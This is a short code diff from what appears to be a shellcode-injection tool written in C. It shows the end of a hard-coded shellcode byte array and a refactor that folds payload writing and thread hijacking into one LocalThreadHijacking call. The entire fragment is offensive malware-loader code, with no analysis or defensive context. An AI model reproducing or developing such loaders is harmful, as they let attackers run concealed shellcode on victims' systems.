@@ -15,19 +15,9 @@ int main()
   0x89, 0xe1, 0x48, 0x83, 0xec, 0x50, 0xff, 0xd7, 0x48, 0x83, 0xc4, 0x68, 0xc3 };
 
 	SIZE_T PayloadSize = sizeof(Shellcode);
-	HANDLE ThreadHandle = NULL;
-	PVOID TargetPayloadBuffer = NULL;
 
-	if (!WritePayload(Shellcode, PayloadSize, &TargetPayloadBuffer, &ThreadHandle))
+	if (!LocalThreadHijacking(Shellcode, PayloadSize))
 	{
-		WARN("Failed To Write Shellcode To Local Process!");
-		PRINT_ERROR("WritePayload");
-		return 1;
-	}
-
-	if (!HijackLocalThread(ThreadHandle, TargetPayloadBuffer))
-	{
-		WARN("Failed To Hijack Local Thread!");
 		PRINT_ERROR("HijackLocalThread");
 		return 1;
 	}
